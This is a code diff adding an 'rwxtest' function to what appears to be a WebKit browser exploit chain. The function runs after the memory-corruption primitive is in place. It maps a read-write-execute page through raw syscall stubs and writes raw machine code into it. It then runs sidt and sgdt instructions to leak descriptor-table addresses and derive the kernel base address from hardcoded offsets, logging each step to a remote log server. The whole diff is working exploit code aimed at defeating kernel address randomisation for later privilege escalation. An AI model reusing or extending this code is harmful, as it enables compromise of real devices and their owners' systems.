@@ -2604,6 +2604,88 @@ async function loadPayload(url, vorab) {
   return started;
 }
 
+/* rwxtest — anonymous RWX mmap executability + sidt/sgdt kbase probe.
+ * Runs AFTER the WebKit primitive is established. Steps:
+ *   1. mmap(NULL,0x1000,7,0x1002,-1,0) — direct PROT_RWX anonymous page
+ *   2. Write bare-ret (C3) → call → log "bare ret SURVIVED" (page is executable)
+ *   3. Write sidt [rdi]; ret (0F 01 0F C3) → call → log idtr, derive kbase
+ *   4. Write sgdt [rdi]; ret (0F 01 07 C3) → call → log gdt base, derive kbase
+ * Log lines are synced to log-server via say() before each call.
+ * When the process dies at a step, the last logged line marks the failure point. */
+export function rwxtest(ctx) {
+  STATE.ctx = ctx;
+  const say = function(msg) { ctx.mark("rwx", msg); };
+
+  const noStub = seedStubs();
+  if (noStub.length) {
+    say("missing stubs: " + noStub.join(",") + " -- cannot call mmap");
+    return;
+  }
+
+  // mmap(NULL, 0x1000, PROT_READ|PROT_WRITE|PROT_EXEC=7, MAP_PRIVATE|MAP_ANON=0x1002, -1, 0)
+  const mr = sc(S.mmap, 0, 0x1000, 7, 0x1002, -1, 0);
+  const pg = v(mr.lo >>> 0, mr.hi >>> 0);
+  say("mmap RWX rc=" + (mr.lo >>> 0) + " e=" + host().errno()
+      + " addr=0x" + (mr.hi >>> 0).toString(16) + (mr.lo >>> 0).toString(16).padStart(8, "0"));
+  if (mr.i32 === -1 || (mr.hi >>> 0) === 0) {
+    say("mmap FAILED -- no exec page");
+    return;
+  }
+
+  // Test 1: bare ret (C3) — proves the page is actually executable
+  codeAt(pg, 0).hex("c3");
+  say("calling bare ret");
+  try {
+    const r1 = ctx.callAddr(pg, []);
+    say("bare ret SURVIVED -- page is executable (rax.lo=" + (r1 && r1.lo) + ")");
+  } catch (e) {
+    say("bare ret THREW: " + (e && e.message || String(e)));
+    return;
+  }
+
+  // Test 2: sidt [rdi]; ret (0F 01 0F C3) — leaks IDTR.base → kbase = base - 0x21c1a00
+  const idtBuf = alloc(16);
+  idtBuf.u8.fill(0);
+  codeAt(pg, 0).hex("0f010fc3");
+  say("calling sidt");
+  try {
+    ctx.callAddr(pg, [idtBuf.at]);
+    const idtBaseLo = idtBuf.dv.getUint32(2, true) >>> 0;
+    const idtBaseHi = idtBuf.dv.getUint32(6, true) >>> 0;
+    const idtLimit  = idtBuf.dv.getUint16(0, true);
+    say("sidt SURVIVED idtr=0x" + idtBaseHi.toString(16) + idtBaseLo.toString(16).padStart(8, "0")
+        + " limit=0x" + idtLimit.toString(16));
+    const borrow = (idtBaseLo >>> 0) < 0x21c1a00 ? 1 : 0;
+    const kbLo   = (idtBaseLo - 0x21c1a00) >>> 0;
+    const kbHi   = (idtBaseHi - borrow) >>> 0;
+    say("kbase=0x" + kbHi.toString(16) + kbLo.toString(16).padStart(8, "0") + "  (sidt: idtr-0x21c1a00)");
+  } catch (e) {
+    say("sidt THREW: " + (e && e.message || String(e)) + " -- falling to sgdt");
+  }
+
+  // Test 3: sgdt [rdi]; ret (0F 01 07 C3) — leaks GDTR.base → kbase = base - 0x21c0000
+  const gdtBuf = alloc(16);
+  gdtBuf.u8.fill(0);
+  codeAt(pg, 0).hex("0f0107c3");
+  say("calling sgdt");
+  try {
+    ctx.callAddr(pg, [gdtBuf.at]);
+    const gdtBaseLo = gdtBuf.dv.getUint32(2, true) >>> 0;
+    const gdtBaseHi = gdtBuf.dv.getUint32(6, true) >>> 0;
+    const gdtLimit  = gdtBuf.dv.getUint16(0, true);
+    say("sgdt SURVIVED gdt=0x" + gdtBaseHi.toString(16) + gdtBaseLo.toString(16).padStart(8, "0")
+        + " limit=0x" + gdtLimit.toString(16));
+    const borrow2 = (gdtBaseLo >>> 0) < 0x21c0000 ? 1 : 0;
+    const kb2Lo   = (gdtBaseLo - 0x21c0000) >>> 0;
+    const kb2Hi   = (gdtBaseHi - borrow2) >>> 0;
+    say("kbase=0x" + kb2Hi.toString(16) + kb2Lo.toString(16).padStart(8, "0") + "  (sgdt: gdt-0x21c0000)");
+  } catch (e) {
+    say("sgdt THREW: " + (e && e.message || String(e)));
+  }
+
+  say("rwxtest done");
+}
+
 /* End of file */
 export async function runAfterglow(ctx, opts) {
   const max = (opts && opts.tries) || 4;
